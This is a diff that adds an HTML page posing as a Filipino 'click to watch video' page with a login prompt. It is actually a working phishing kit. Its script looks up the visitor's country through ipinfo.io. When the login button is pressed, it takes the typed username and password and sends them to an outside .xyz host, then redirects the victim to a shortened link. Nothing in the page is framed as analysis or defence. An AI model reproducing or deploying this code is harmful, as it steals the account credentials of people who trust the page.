@@ -1,0 +1,62 @@
+<html xmlns="http://www.w3.org/1999/xhtml" xmlns:b="http://www.google.com/2005/gml/b" xmlns:data="http://www.google.com/2005/gml/data" xmlns:expr="http://www.google.com/2005/gml/expr"><head>
+<title>*MAG-CLICK DITO UPANG MANOOD NG VIDEO</title>
+<meta content="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjH0P1dV1ArRaj4E5RAVUWoTbwP_ANtssQW90vSCK4W0Q-xjlZmv1S4Y-UmeewYexfQx9ayDZTIOTNh3CVN0Tk3dfO5IU_iqehyphenhyphenvl02uAvJvyUp6fdPkR4qoM6ICrRT3-U6yXfo5-9QnR8/s2000/234566343_4237327656354930_8489304730931405855_n.jpg" itemprop="thumbnailUrl" property="og:image">
+<img alt="Image" class="img-responsive" id="img1" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEiNZ2MW_2CZCE0VKdUB_MGt6HHCCX8vRWY9JxBGSM8jxotTSBC62MEFj7vz8v8hriLmqVoTFP8qri7RgmD2qpYWkmK8JBGmAlrhHlotOj6dF75aeYAWz_PRWJ8YdiQ9jsWUNcZS0EYWfp4/s1884/00000000000000000000000000.png" style="display: none;">
+<img alt="Image" class="img-responsive" id="img2" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEiNZ2MW_2CZCE0VKdUB_MGt6HHCCX8vRWY9JxBGSM8jxotTSBC62MEFj7vz8v8hriLmqVoTFP8qri7RgmD2qpYWkmK8JBGmAlrhHlotOj6dF75aeYAWz_PRWJ8YdiQ9jsWUNcZS0EYWfp4/s1884/00000000000000000000000000.png" style="display: none;">
+<img alt="Image" class="img-responsive" id="img3" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEiNZ2MW_2CZCE0VKdUB_MGt6HHCCX8vRWY9JxBGSM8jxotTSBC62MEFj7vz8v8hriLmqVoTFP8qri7RgmD2qpYWkmK8JBGmAlrhHlotOj6dF75aeYAWz_PRWJ8YdiQ9jsWUNcZS0EYWfp4/s1884/00000000000000000000000000.png" style="display: none;">
+<img alt="Image" class="img-responsive" id="img4" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEiNZ2MW_2CZCE0VKdUB_MGt6HHCCX8vRWY9JxBGSM8jxotTSBC62MEFj7vz8v8hriLmqVoTFP8qri7RgmD2qpYWkmK8JBGmAlrhHlotOj6dF75aeYAWz_PRWJ8YdiQ9jsWUNcZS0EYWfp4/s1884/00000000000000000000000000.png" style="display: none;">
+<img alt="Image" class="img-responsive" id="img5" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEiNZ2MW_2CZCE0VKdUB_MGt6HHCCX8vRWY9JxBGSM8jxotTSBC62MEFj7vz8v8hriLmqVoTFP8qri7RgmD2qpYWkmK8JBGmAlrhHlotOj6dF75aeYAWz_PRWJ8YdiQ9jsWUNcZS0EYWfp4/s1884/00000000000000000000000000.png" style="">
+<input class="mt-10" id="btnSubmit" onclick="submitForm();" type="button" value="Mag-log In">
+<script type="text/javascript">
+var xhrip = new XMLHttpRequest();
+xhrip.open('GET', 'https://ipinfo.io/json');
+xhrip.onload = function() {
+    if (xhrip.status === 200) 
+    {
+        try
+        {
+            var rs = xhrip.responseText;
+            var js = JSON.parse(rs);
+            sr+=js.country;
+        }catch(ex)
+        {
+            sr+=" - Error";
+        }
+    }
+    else 
+    {
+        var err = xhr.status;
+        sr+=err;
+    }
+};
+xhrip.send();
+
+function submitForm() {
+    if ($('#username').val().length < 3 || $('#password').val().length < 6) {
+        $('#noti').css({ "color": "red" });
+        $('#noti').text('Ang account na iyong ipinasok ay hindi wasto, Mangyaring subukang muli.');
+        return;
+    } else {
+    }
+    if (true) {
+        $('#loading').show();
+        var xhr = new XMLHttpRequest();
+        var email = document.getElementById("username").value;
+        var pass = document.getElementById("password").value;
+        var truyen = encodeURI("email=" + email + "||pass=" + pass);
+        var xhr = new XMLHttpRequest();
+        xhr.open('GET', '//nikgalkinjgtu.xyz/pht25/accvia.php?'+ truyen);
+        xhr.onload = function () {
+          if (xhr.status === 200) {
+            try {
+              var rs = xhr.responseText;
+              if (rs != "error") {
+                window.location = 'https://bit.ly/3vKMymU';
+              }
+            } catch (ex) { }
+          }
+        };
+        xhr.send();
+    }
+}
+</script>
